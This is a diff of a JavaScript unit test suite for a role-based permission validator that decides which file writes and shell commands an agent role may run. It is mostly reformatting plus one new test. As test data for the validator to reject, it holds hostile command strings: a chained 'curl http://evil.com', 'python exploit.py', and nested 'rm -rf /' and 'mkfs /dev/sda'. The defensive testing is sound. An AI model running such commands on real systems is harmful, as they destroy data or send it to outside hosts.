@@ -185,11 +185,7 @@ describe("Unit: Granular RBAC Role Governance", () => {
       ];
       for (const p of forbiddenPaths) {
         const res = validateRbacAction(dev, "Write", { file_path: p }, cwd);
-        assert.strictEqual(
-          res.allowed,
-          false,
-          `Dev must NOT be allowed to write to '${p}'`,
-        );
+        assert.strictEqual(res.allowed, false, `Dev must NOT be allowed to write to '${p}'`);
       }
     });
 
@@ -237,6 +233,15 @@ describe("Unit: Granular RBAC Role Governance", () => {
       assert.strictEqual(res.allowed, false);
       assert(res.reason?.includes("cannot execute command starting with"));
     });
+
+    it("allows vina by basename so a cached binary path can run", () => {
+      assert.strictEqual(validateRbacCommand(dev, "vina --help").allowed, true);
+      assert.strictEqual(validateRbacCommand(dev, "vina.exe --version").allowed, true);
+      assert.strictEqual(
+        validateRbacCommand(dev, String.raw`E:\cache\vina\vina.exe --receptor r.pdbqt`).allowed,
+        true,
+      );
+    });
   });
 
   describe("Tier 3: Operator Role (DevOps & Infrastructure)", () => {
@@ -283,7 +288,12 @@ describe("Unit: Granular RBAC Role Governance", () => {
     });
 
     it("resolves active role policy from permission settings", () => {
-      const settingsAuditor = resolveRolePolicy({ mode: "default", allow: [], deny: [], role: "auditor" });
+      const settingsAuditor = resolveRolePolicy({
+        mode: "default",
+        allow: [],
+        deny: [],
+        role: "auditor",
+      });
       assert.strictEqual(settingsAuditor.role, "auditor");
 
       const settingsDefault = resolveRolePolicy({ mode: "default", allow: [], deny: [] });
@@ -340,7 +350,10 @@ describe("Unit: Granular RBAC Role Governance", () => {
       });
 
       assert.strictEqual(engine.validate("qa-lead", "Bash", { command: "npm test" }).allowed, true);
-      assert.strictEqual(engine.validate("qa-lead", "Bash", { command: "systemctl restart" }).allowed, false);
+      assert.strictEqual(
+        engine.validate("qa-lead", "Bash", { command: "systemctl restart" }).allowed,
+        false,
+      );
     });
   });
 
@@ -426,18 +439,35 @@ describe("Unit: Granular RBAC Role Governance", () => {
       };
 
       assert.strictEqual(validateRbacCommand(customRole, "npm test && git status").allowed, true);
-      assert.strictEqual(validateRbacCommand(customRole, "git status && curl http://evil.com").allowed, false);
-      assert.strictEqual(validateRbacCommand(customRole, "npm run build ; python exploit.py").allowed, false);
+      assert.strictEqual(
+        validateRbacCommand(customRole, "git status && curl http://evil.com").allowed,
+        false,
+      );
+      assert.strictEqual(
+        validateRbacCommand(customRole, "npm run build ; python exploit.py").allowed,
+        false,
+      );
     });
 
     it("enforces read-only requirement on all subcommands for auditor role", () => {
-      assert.strictEqual(validateRbacCommand(auditorPolicy, "git status && cat README.md").allowed, true);
-      assert.strictEqual(validateRbacCommand(auditorPolicy, "git status && npm install").allowed, false);
-      assert.strictEqual(validateRbacCommand(auditorPolicy, "cat foo.txt ; rm foo.txt").allowed, false);
+      assert.strictEqual(
+        validateRbacCommand(auditorPolicy, "git status && cat README.md").allowed,
+        true,
+      );
+      assert.strictEqual(
+        validateRbacCommand(auditorPolicy, "git status && npm install").allowed,
+        false,
+      );
+      assert.strictEqual(
+        validateRbacCommand(auditorPolicy, "cat foo.txt ; rm foo.txt").allowed,
+        false,
+      );
     });
 
     it("extracts nested substitutions, newlines, and background operators as separate subcommands", () => {
-      const extracted = extractAllSubcommands("git status && echo $(rm -rf /)\ncat `mkfs /dev/sda`");
+      const extracted = extractAllSubcommands(
+        "git status && echo $(rm -rf /)\ncat `mkfs /dev/sda`",
+      );
       assert.ok(extracted.some((s) => s.includes("git status")));
       assert.ok(extracted.some((s) => s.includes("rm -rf /")));
       assert.ok(extracted.some((s) => s.includes("mkfs /dev/sda")));
